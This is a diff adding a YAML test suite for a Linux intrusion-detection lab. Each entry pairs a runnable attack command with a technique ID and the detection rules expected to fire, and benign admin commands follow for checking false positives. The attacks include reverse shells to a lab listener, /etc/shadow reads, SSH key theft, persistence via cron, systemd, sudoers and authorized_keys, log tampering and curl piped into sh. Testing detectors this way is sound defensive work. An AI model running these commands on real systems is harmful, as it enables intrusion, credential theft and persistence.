@@ -1,0 +1,74 @@
+# What the lab runs. `expect` lists rules of which at least one must fire.
+# `expect: []` marks an attack we know we miss: it stays in the score.
+listener: 10.66.0.1:4444
+attacks:
+  - {name: "Bash reverse shell via /dev/tcp", technique: T1059.004, expect: [ARG-001, ARG-002],
+     run: "bash -c 'bash -i >& /dev/tcp/10.66.0.1/4444 0>&1'"}
+  - {name: "Python reverse shell, socket on stdin", technique: T1059.006, expect: [ARG-001],
+     run: "python3 -c 'import socket,os;s=socket.create_connection((\"10.66.0.1\",4444));[os.dup2(s.fileno(),f) for f in (0,1,2)];os.execl(\"/bin/sh\",\"sh\")'"}
+  - {name: "Python reverse shell behind a pseudo-terminal", technique: T1059.006, expect: [ARG-003],
+     run: "python3 -c 'import socket,os,pty;s=socket.create_connection((\"10.66.0.1\",4444));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn(\"/bin/sh\")'"}
+  - {name: "Reverse shell with a renamed bash", technique: T1036.003, expect: [ARG-022],
+     run: "cp /bin/bash /opt/kworker; python3 -c 'import socket,os;s=socket.create_connection((\"10.66.0.1\",4444));[os.dup2(s.fileno(),f) for f in (0,1,2)];os.execl(\"/opt/kworker\",\"kworker\")'"}
+  - {name: "Netcat and named pipe reverse shell", technique: T1059.004, expect: [],
+     why: "The shell only sees pipes; netcat owns the socket",
+     run: "rm -f /run/f; mkfifo /run/f; cat /run/f | sh -i 2>&1 | nc -N 10.66.0.1 4444 > /run/f"}
+  - {name: "Fileless execution from a memfd", technique: T1620, expect: [ARG-004],
+     run: "python3 -c 'import os;f=os.memfd_create(\"x\");os.write(f,open(\"/bin/true\",\"rb\").read());os.execve(f,[\"x\"],{})'"}
+  - {name: "Dropper in /dev/shm", technique: T1036.005, expect: [ARG-005],
+     run: "cp /usr/bin/id /dev/shm/.x; /dev/shm/.x"}
+  - {name: "Setuid shell planted by root, used by nobody", technique: T1548.001, expect: [ARG-006],
+     run: "cp /bin/bash /var/tmp/.b; chmod 4755 /var/tmp/.b; setpriv --reuid 65534 --regid 65534 --clear-groups /var/tmp/.b -p -c id"}
+  - {name: "Setuid bit with chmod", technique: T1548.001, expect: [ARG-007],
+     run: "cp /usr/bin/id /opt/idcopy; chmod u+s /opt/idcopy"}
+  - {name: "Read /etc/shadow", technique: T1003.008, expect: [ARG-008], run: "cat /etc/shadow"}
+  - {name: "Read /etc/shadow through io_uring", technique: T1003.008, expect: [ARG-008],
+     run: "/opt/argos/build/uring_cat /etc/shadow"}
+  - {name: "Read /etc/shadow through a renamed hard link", technique: T1003.008, expect: [],
+     why: "Reads are filtered by file name in the kernel",
+     run: "ln /etc/shadow /etc/notes; cat /etc/notes; rm /etc/notes"}
+  - {name: "Steal an SSH private key", technique: T1552.004, expect: [ARG-009],
+     run: "tar cf /dev/null /root/.ssh/id_ed25519; base64 /root/.ssh/id_ed25519"}
+  - {name: "Cron persistence", technique: T1053.003, expect: [ARG-010],
+     run: "echo '* * * * * root true' > /etc/cron.d/upd"}
+  - {name: "Systemd service persistence", technique: T1543.002, expect: [ARG-011],
+     run: "printf '[Service]\\nExecStart=/bin/true\\n' > /etc/systemd/system/upd.service"}
+  - {name: "Backdoor in .bashrc", technique: T1546.004, expect: [ARG-012], run: "echo true >> /root/.bashrc"}
+  - {name: "Add an SSH authorized key", technique: T1098.004, expect: [ARG-013],
+     run: "echo 'ssh-ed25519 AAAA attacker' >> /root/.ssh/authorized_keys"}
+  - {name: "Rootkit-style ld.so.preload", technique: T1574.006, expect: [ARG-014],
+     run: ": > /etc/ld.so.preload; rm /etc/ld.so.preload"}
+  - {name: "Attach to a process with ptrace", technique: T1055.008, expect: [ARG-015],
+     run: "sleep 2 & python3 -c 'import ctypes,sys;ctypes.CDLL(None).ptrace(16,int(sys.argv[1]),0,0)' $!; kill -9 $!"}
+  - {name: "Load a kernel module", technique: T1547.006, expect: [ARG-016], run: "modprobe dummy"}
+  - {name: "Passwordless sudo drop-in", technique: T1548.003, expect: [ARG-017],
+     run: "echo 'nobody ALL=(ALL) NOPASSWD:ALL' > /etc/sudoers.d/x; rm /etc/sudoers.d/x"}
+  - {name: "Truncate auth.log", technique: T1070.002, expect: [ARG-018], run: ": > /var/log/auth.log"}
+  - {name: "Delete auth.log", technique: T1070.002, expect: [],
+     why: "No hook on unlink yet", run: "echo x > /opt/a; mv /opt/a /var/log/auth.log; rm /var/log/auth.log"}
+  - {name: "curl piped into sh", technique: T1105, expect: [ARG-019],
+     run: "sh -c 'curl -s --max-time 1 http://10.66.0.1:1/a | sh'"}
+  - {name: "Command injection through a PHP worker", technique: T1505.003, expect: [ARG-020],
+     run: "cp /usr/bin/python3 /usr/local/sbin/php-fpm8.3; /usr/local/sbin/php-fpm8.3 -c 'import os;os.system(\"id; uname -a\")'"}
+
+benign:
+  - {name: "Install a package that ships a service and a cron job",
+     run: "mkdir -p /opt/p/DEBIAN /opt/p/etc/cron.d /opt/p/usr/lib/systemd/system; printf 'Package: demo\\nVersion: 1\\nArchitecture: all\\nMaintainer: a <a@example.org>\\nDescription: d\\n' > /opt/p/DEBIAN/control; echo '# x' > /opt/p/etc/cron.d/demo; echo '[Service]' > /opt/p/usr/lib/systemd/system/demo.service; dpkg-deb -b /opt/p /opt/p.deb; dpkg -i /opt/p.deb"}
+  - {name: "Create a user and set a password", run: "useradd -m -s /bin/bash ana; echo ana:s3cret | chpasswd"}
+  - {name: "Use sudo", run: "sudo -n true; sudo -n -u ana id"}
+  - {name: "SSH login running a remote command",
+     run: "ssh -o StrictHostKeyChecking=no -i /root/.ssh/id_ed25519 root@127.0.0.1 'bash -c \"uptime\"'"}
+  - {name: "Generate an SSH key", run: "rm -f /opt/k; ssh-keygen -q -t ed25519 -N '' -f /opt/k"}
+  - {name: "Git repository work",
+     run: "cd /opt; git init -q r; cd r; git config user.email a@example.org; git config user.name a; for i in 1 2 3 4 5; do echo $i > f; git add f; git commit -qm $i; done; git log --oneline"}
+  - {name: "Search and archive /usr", run: "find /usr/share -name '*.txt' | head -50; tar cf /dev/null /usr/lib/python3"}
+  - {name: "Rotate logs", run: "seq 1000 >> /var/log/syslog; printf '/var/log/syslog {\\n rotate 1\\n copytruncate\\n su root root\\n}\\n' > /opt/lr; logrotate -f /opt/lr"}
+  - {name: "Debug a program with strace", run: "strace -o /dev/null -f sh -c 'ls /'"}
+  - {name: "Shell loop with 300 short processes", run: "for i in $(seq 300); do /bin/true; done"}
+  - {name: "Run a Python script from /tmp", run: "echo 'print(1)' > /tmp/a.py; python3 /tmp/a.py"}
+  - {name: "Local HTTP health check with curl", run: "curl -s http://127.0.0.1:8000/ | head -1"}
+  - {name: "Installer unpacked and run in /tmp", noisy: true,
+     run: "printf '#!/bin/sh\\necho installing\\n' > /tmp/setup.run; chmod +x /tmp/setup.run; /tmp/setup.run"}
+  - {name: "Administrator edits a crontab", noisy: true, run: "echo '0 3 * * * /bin/true' | crontab -"}
+  - {name: "Deploy script downloads, then calls the shell", noisy: true,
+     run: "python3 -c 'import urllib.request,os;urllib.request.urlopen(\"http://127.0.0.1:8000/\").read();os.system(\"ls /\")'"}
